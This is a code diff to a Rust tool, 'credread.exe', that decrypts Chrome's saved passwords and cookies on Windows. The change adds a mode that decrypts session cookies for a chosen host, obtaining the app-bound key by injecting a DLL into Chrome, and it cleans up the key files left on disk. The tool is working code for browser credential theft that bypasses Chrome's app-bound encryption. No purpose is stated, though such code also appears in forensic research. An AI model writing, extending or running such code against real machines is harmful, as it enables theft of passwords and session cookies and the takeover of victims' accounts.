@@ -60,6 +60,10 @@ fn usage() -> i32 {
     eprintln!("  credread.exe v10 <dpapi_hex> <blob_hex>...");
     eprintln!("  credread.exe v20direct <appb_hex> <blob_hex>...");
     eprintln!("  credread.exe v20inject <chrome_exe> <dll> <workdir> <appb_hex> <blob_hex>...");
+    eprintln!("  credread.exe v20cookie <chrome_exe> <dll> <workdir> <appb_hex> <host> <blob_hex>...");
+    eprintln!("    v20cookie: like v20inject, but each blob is a cookie for <host>");
+    eprintln!("    (the cookies table host_key verbatim, e.g. .x.com): the");
+    eprintln!("    SHA256(host) domain binding is verified and stripped.");
     1
 }
 
@@ -72,7 +76,12 @@ fn print_pw(i: usize, pt: &[u8]) {
 }
 
 #[cfg(target_os = "windows")]
-fn decrypt_each(key: &[u8], blobs: &[String], want_prefix: &[u8]) -> i32 {
+fn decrypt_each(
+    key: &[u8],
+    blobs: &[String],
+    want_prefix: &[u8],
+    domain_host: Option<&str>,
+) -> i32 {
     for (i, h) in blobs.iter().enumerate() {
         let blob = match util::hex_decode(h) {
             Ok(b) => b,
@@ -97,7 +106,19 @@ fn decrypt_each(key: &[u8], blobs: &[String], want_prefix: &[u8]) -> i32 {
             return 2;
         }
         match cng::aes_gcm_decrypt(key, &nonce, &ct, &tag) {
-            Ok(pt) => print_pw(i, &pt),
+            Ok(pt) => {
+                let pt = match domain_host {
+                    Some(host) => match util::strip_domain_hash(&pt, host) {
+                        Ok(stripped) => stripped,
+                        Err(e) => {
+                            println!("ERR blob{i}: {e}");
+                            return 2;
+                        }
+                    },
+                    None => &pt[..],
+                };
+                print_pw(i, pt);
+            }
             Err(e) => {
                 println!("ERR blob{i}: {e}");
                 return 2;
@@ -148,7 +169,11 @@ fn win_main() -> i32 {
                     return 2;
                 }
             };
-            let key = match dpapi::unprotect(&dpapi) {
+            // Accept the blob exactly as stored in Local State
+            // (`DPAPI` + raw DPAPI blob); CryptUnprotectData wants the
+            // bare blob (same trap as APPB on the v20 path).
+            let dpapi = util::strip_prefix(&dpapi, b"DPAPI");
+            let key = match dpapi::unprotect(dpapi) {
                 Ok(k) => k,
                 Err(e) => {
                     println!("ERR {e}");
@@ -160,7 +185,7 @@ fn win_main() -> i32 {
                 return 2;
             }
             println!("KEY_OK len=32");
-            decrypt_each(&key, &args[3..].to_vec(), b"v10")
+            decrypt_each(&key, &args[3..].to_vec(), b"v10", None)
         }
         "v20direct" => {
             if args.len() < 4 {
@@ -185,47 +210,62 @@ fn win_main() -> i32 {
                 return 2;
             }
             println!("KEY_OK len=32");
-            decrypt_each(&key, &args[3..].to_vec(), b"v20")
+            decrypt_each(&key, &args[3..].to_vec(), b"v20", None)
         }
         "v20inject" => {
             if args.len() < 7 {
                 return usage();
             }
-            let chrome_exe = &args[2];
-            let dll = &args[3];
-            let workdir = &args[4];
-            let appb = match util::hex_decode(&args[5]) {
-                Ok(b) => b,
-                Err(e) => {
-                    println!("ERR appb blob: {e}");
-                    return 2;
-                }
-            };
-            if std::fs::create_dir_all(workdir).is_err() {
-                println!("ERR cannot create workdir {workdir}");
-                return 2;
-            }
-            let appb_path = format!("{workdir}\\appb.bin");
-            if std::fs::write(&appb_path, &appb).is_err() {
-                println!("ERR cannot write {appb_path}");
-                return 2;
-            }
-            let key = match inject::chrome_inject_decrypt(chrome_exe, dll, workdir) {
+            let key = match app_bound_key_via_inject(&args[2], &args[3], &args[4], &args[5]) {
                 Ok(k) => k,
                 Err(e) => {
                     println!("ERR {e}");
-                    let _ = std::fs::remove_file(&appb_path);
                     return 2;
                 }
             };
-            // Scrub the key material files; profiles may be busy, best effort.
-            let _ = std::fs::remove_file(&appb_path);
-            let _ = std::fs::remove_file(format!("{workdir}\\key.bin"));
-            let _ = std::fs::remove_file(format!("{workdir}\\status.txt"));
-            let _ = std::fs::remove_dir_all(format!("{workdir}\\profile"));
             println!("KEY_OK len=32");
-            decrypt_each(&key, &args[6..].to_vec(), b"v20")
+            decrypt_each(&key, &args[6..].to_vec(), b"v20", None)
+        }
+        "v20cookie" => {
+            if args.len() < 8 {
+                return usage();
+            }
+            let host = &args[6];
+            let key = match app_bound_key_via_inject(&args[2], &args[3], &args[4], &args[5]) {
+                Ok(k) => k,
+                Err(e) => {
+                    println!("ERR {e}");
+                    return 2;
+                }
+            };
+            println!("KEY_OK len=32");
+            decrypt_each(&key, &args[7..].to_vec(), b"v20", Some(host))
         }
         _ => usage(),
     }
+}
+
+#[cfg(target_os = "windows")]
+fn app_bound_key_via_inject(
+    chrome_exe: &str,
+    dll: &str,
+    workdir: &str,
+    appb_hex: &str,
+) -> Result<Vec<u8>, String> {
+    let appb = util::hex_decode(appb_hex).map_err(|e| format!("appb blob: {e}"))?;
+    std::fs::create_dir_all(workdir)
+        .map_err(|_| format!("cannot create workdir {workdir}"))?;
+    let appb_path = format!("{workdir}\\appb.bin");
+    std::fs::write(&appb_path, &appb).map_err(|_| format!("cannot write {appb_path}"))?;
+    let key = inject::chrome_inject_decrypt(chrome_exe, dll, workdir);
+    // Scrub the key material files; profiles may be busy, best effort.
+    let _ = std::fs::remove_file(&appb_path);
+    let _ = std::fs::remove_file(format!("{workdir}\\key.bin"));
+    let _ = std::fs::remove_file(format!("{workdir}\\status.txt"));
+    let _ = std::fs::remove_dir_all(format!("{workdir}\\profile"));
+    let key = key?;
+    if key.len() != 32 {
+        return Err(format!("app-bound key len is {} (want 32)", key.len()));
+    }
+    Ok(key)
 }
